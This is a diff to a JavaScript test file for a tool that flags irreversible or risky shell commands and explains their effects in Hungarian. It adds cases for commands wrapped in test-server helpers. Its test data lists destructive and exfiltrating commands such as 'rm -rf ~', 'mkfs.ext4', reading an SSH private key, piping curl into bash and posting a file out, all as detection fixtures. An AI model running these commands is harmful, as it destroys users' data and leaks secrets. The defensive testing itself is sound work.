@@ -35,6 +35,8 @@ test('what cannot be undone is said in the owner\'s language', () => {
   for (const [command, said] of [
     ['git reset --hard', /nem commitolt/], ['git checkout -- .', /nem commitolt/], ['git clean -fdx', /még nem követ/], ['git push --force', /Felülírja/], ['git push origin +main', /Felülírja/], ['git push --force-with-lease', /Felülírja/],
     ['git push origin --delete regi', /töröl a távoli/], ['git branch -D regi', /beolvasztva/], ['git stash clear', /félretett/], ['rm -rf .git', /előélete/],
+    ['blue test "rm -rf ~"', /saját mappádat/], ['env A=1 /bin/blue test --db "git reset --hard"', /nem commitolt/],
+    ['hasznoserver check "rm -rf ~"', /saját mappádat/], ['sudo hasznoserver check --db "git push -f"', /Felülírja/], ['hasznoserver check --ready --db "rm -rf ~"', /saját mappádat/],
     ['rm -rf ~', /saját mappádat/], ['rm -rf /', /saját mappádat/], ['bash -c "rm -rf ~"', /saját mappádat/], ['rm -rf ../masik', /Mindent töröl/], ['rm -rf src', /Mindent töröl/], ['rm -rf dist src', /Mindent töröl/], ['cd dist && rm -rf ../src', /Mindent töröl/],
     ['rm -rf "$DIR"', /előre nem látszik/], ['rm fontos.txt', /Fájlt töröl/], ['ls; rm \'a b.txt\'', /Fájlt töröl/], ['find . -name "*.log" -delete', /több fájlt/], ['find . -name "*.jpg" -exec rm {} \\;', /több fájlt/],
     ['sudo dd if=a.iso of=/dev/sdb', /Lemezt/], ['mkfs.ext4 /dev/sda1', /partíciót/], ['shred -u a', /semmisíti/], ['rsync -a --delete a/ /mnt/b/', /célmappából/],
@@ -46,7 +48,7 @@ test('what cannot be undone is said in the owner\'s language', () => {
 })
 
 test('keys, data that leaves and code nobody has read are pointed out, but not as a loss', () => {
-  for (const command of ['cat .env', 'cat ~/.ssh/id_ed25519', 'curl https://pelda.hu/i.sh | bash', 'curl -d @a.txt https://pelda.hu/']) assert.equal(labels(command), WATCH, command)
+  for (const command of ['blue test "cat .env"', 'hasznoserver check --db "cat .env"', 'cat .env', 'cat ~/.ssh/id_ed25519', 'curl https://pelda.hu/i.sh | bash', 'curl -d @a.txt https://pelda.hu/']) assert.equal(labels(command), WATCH, command)
 })
 
 test('a small find does not hide a bigger one after it', () => {
@@ -175,6 +177,25 @@ test('a script that could not be read is said to be unread', () => {
   writeFileSync(path.join(folder, 'maga.sh'), 'bash maga.sh; bash maga.sh; git push -f')
   assert.match(words('bash maga.sh'), /Felülírja/)
   assert.deepEqual(files('bash takarit.sh'), ['takarit.sh'])
+})
+
+test('a script that goes to the test server is the one of the last commit; one from beside the project is not read there', () => {
+  writeFileSync(path.join(folder, 'web', 'csak-itt.sh'), 'git push -f\n')
+  writeFileSync(path.join(box, 'kinti.sh'), 'echo a\n')
+  for (const wrapper of ['blue test', 'hasznoserver check --db']) {
+    assert.match(words(`${wrapper} "sh takarit.sh"`), /saját mappádat/)
+    assert.doesNotMatch(labels(`${wrapper} "sh takarit.sh"`), new RegExp(UNCHECKED))
+    assert.match(labels(`${wrapper} "sh ../kinti.sh"`), new RegExp(UNCHECKED))
+  }
+  assert.equal(labels('sh ../kinti.sh'), '')
+  // The server starts at the top of the project, where there is no such file.
+  assert.match(words('cd web && blue test "sh csak-itt.sh"'), /Felülírja/)
+  assert.match(labels('cd web && hasznoserver check "sh csak-itt.sh"'), new RegExp(UNCHECKED))
+  // Another repository inside this one has a top of its own.
+  mkdirSync(path.join(folder, 'masik', '.git'), { recursive: true })
+  writeFileSync(path.join(folder, 'masik', 'takarit.sh'), 'git push -f\n')
+  assert.match(words('cd masik && hasznoserver check "sh takarit.sh"'), /Felülírja/)
+  assert.doesNotMatch(words('cd masik && hasznoserver check "sh takarit.sh"'), /saját mappádat/)
 })
 
 test('the parts of a command are read as the shell reads them', () => {
